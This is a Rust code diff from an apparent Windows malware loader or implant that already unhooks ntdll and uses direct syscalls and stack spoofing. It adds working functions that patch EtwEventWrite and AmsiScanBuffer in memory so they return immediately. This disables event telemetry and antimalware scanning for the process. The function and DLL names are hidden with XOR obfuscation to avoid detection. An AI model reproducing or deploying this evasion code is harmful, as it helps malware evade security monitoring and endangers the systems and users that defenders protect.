@@ -45,6 +45,12 @@ pub fn startup_patches() {
     #[cfg(all(target_os = "windows", feature = "unhook"))]
     unhook_ntdll();
 
+    #[cfg(all(target_os = "windows", target_arch = "x86_64", feature = "etw-patch"))]
+    patch_etw();
+
+    #[cfg(all(target_os = "windows", target_arch = "x86_64", feature = "amsi-patch"))]
+    patch_amsi();
+
     #[cfg(all(target_arch = "x86_64", feature = "stack-spoof"))]
     crate::syscall::init_stack_spoof();
 }
@@ -590,6 +596,92 @@ unsafe fn rebind_ntdll_iat() {
             ft  = ft.add(1);
         }
         break;
+    }
+}
+
+/// Patches EtwEventWrite in the loaded ntdll to return immediately (xor eax,eax; ret).
+/// Stops user-mode ETW telemetry from this process without touching the IAT.
+#[cfg(all(target_os = "windows", target_arch = "x86_64", feature = "etw-patch"))]
+fn patch_etw() {
+    unsafe {
+        // "EtwEventWrite" XOR 0x5A
+        let name = crate::obfs::dec(&[
+            0x1F,0x2E,0x2D,0x1F,0x2C,0x3F,0x34,0x2E,0x0D,0x28,0x33,0x2E,0x3F,0x5A,
+        ]);
+        // ntdll base via PEB InMemoryOrderModuleList[1]
+        let peb: usize;
+        core::arch::asm!("mov {:r}, gs:[0x60]", out(reg) peb, options(nostack, nomem));
+        let ldr      = *((peb + 0x18) as *const usize);
+        let im0_fwd  = *((ldr + 0x20) as *const usize);
+        let im1_fwd  = *(im0_fwd as *const usize);
+        let ntdll_base = *((im1_fwd + 0x20) as *const usize);
+        if ntdll_base == 0 { return; }
+
+        let fn_ptr = match crate::loader::get_export_by_name(ntdll_base, name.as_ptr()) {
+            Some(p) => p as *mut u8,
+            None    => return,
+        };
+
+        let mut base  = fn_ptr;
+        let mut size  = 3usize;
+        let mut old   = 0u32;
+        if crate::syscall::nt_protect(
+            crate::syscall::CURRENT_PROCESS, &mut base, &mut size, 0x40, &mut old,
+        ) != 0 { return; }
+
+        // xor eax, eax (0x33 0xC0) ; ret (0xC3)
+        *fn_ptr            = 0x33;
+        *fn_ptr.add(1)     = 0xC0;
+        *fn_ptr.add(2)     = 0xC3;
+
+        crate::syscall::nt_protect(
+            crate::syscall::CURRENT_PROCESS, &mut base, &mut size, old, &mut old,
+        );
+    }
+}
+
+/// Patches AmsiScanBuffer in amsi.dll to always return AMSI_RESULT_CLEAN (0).
+/// Loads amsi.dll if not already present; no-ops silently if unavailable.
+#[cfg(all(target_os = "windows", target_arch = "x86_64", feature = "amsi-patch"))]
+fn patch_amsi() {
+    unsafe {
+        // "amsi.dll" XOR 0x5A
+        let dll_name = crate::obfs::dec(&[0x3B,0x37,0x29,0x33,0x74,0x3E,0x36,0x36,0x5A]);
+        // Load amsi.dll (already in most processes; force-load if not)
+        let base = {
+            let b = crate::loader::get_module_base(dll_name.as_ptr());
+            if b != 0 { b } else {
+                use windows_sys::Win32::System::LibraryLoader::LoadLibraryA;
+                let h = LoadLibraryA(dll_name.as_ptr());
+                if h == 0 { return; }
+                h as usize
+            }
+        };
+
+        // "AmsiScanBuffer" XOR 0x5A
+        let fn_name = crate::obfs::dec(&[
+            0x1B,0x37,0x29,0x33,0x09,0x39,0x3B,0x34,0x18,0x2F,0x3C,0x3C,0x3F,0x28,0x5A,
+        ]);
+        let fn_ptr = match crate::loader::get_export_by_name(base, fn_name.as_ptr()) {
+            Some(p) => p as *mut u8,
+            None    => return,
+        };
+
+        let mut base_ptr = fn_ptr;
+        let mut size     = 3usize;
+        let mut old      = 0u32;
+        if crate::syscall::nt_protect(
+            crate::syscall::CURRENT_PROCESS, &mut base_ptr, &mut size, 0x40, &mut old,
+        ) != 0 { return; }
+
+        // xor eax, eax (0x33 0xC0) ; ret (0xC3)
+        *fn_ptr        = 0x33;
+        *fn_ptr.add(1) = 0xC0;
+        *fn_ptr.add(2) = 0xC3;
+
+        crate::syscall::nt_protect(
+            crate::syscall::CURRENT_PROCESS, &mut base_ptr, &mut size, old, &mut old,
+        );
     }
 }
 
